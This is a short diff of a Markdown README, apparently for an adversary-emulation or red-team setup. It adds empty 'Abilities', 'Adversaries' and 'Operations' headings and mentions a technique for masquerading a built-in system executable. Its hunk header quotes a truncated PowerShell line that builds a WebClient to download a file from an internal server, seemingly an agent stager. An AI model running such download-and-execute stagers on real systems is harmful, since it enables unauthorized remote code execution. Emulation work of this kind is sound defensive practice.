@@ -28,6 +28,11 @@ $server="http://172.16.150.10:8888";$url="$server/file/download";$wc=New-Object 
 3. Done!
 ![image](https://user-images.githubusercontent.com/71150744/235331283-2cbbf8d8-536f-43b9-b3ad-64ce74995f1f.png)
 
+## Abilities
+
+## Adversaries
+
+## Operations
 
 
 # TTP 1 masquereding built in system executable
